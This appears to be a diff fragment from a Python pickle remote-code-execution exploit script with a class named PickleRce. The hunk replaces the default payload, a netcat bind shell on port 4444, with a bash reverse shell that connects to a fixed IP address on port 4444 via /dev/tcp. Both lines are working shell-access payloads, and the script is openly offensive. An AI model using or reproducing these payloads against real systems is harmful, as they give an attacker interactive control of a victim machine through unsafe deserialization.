@@ -184,7 +184,7 @@ import cPickle
 import sys
 import base64
 
-DEFAULT_COMMAND = "netcat -c '/bin/bash -i' -l -p 4444"
+DEFAULT_COMMAND = "bash -c 'bash -i >& /dev/tcp/192.168.132.225/4444 0>&1'"
 COMMAND = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_COMMAND
 
 class PickleRce(object):
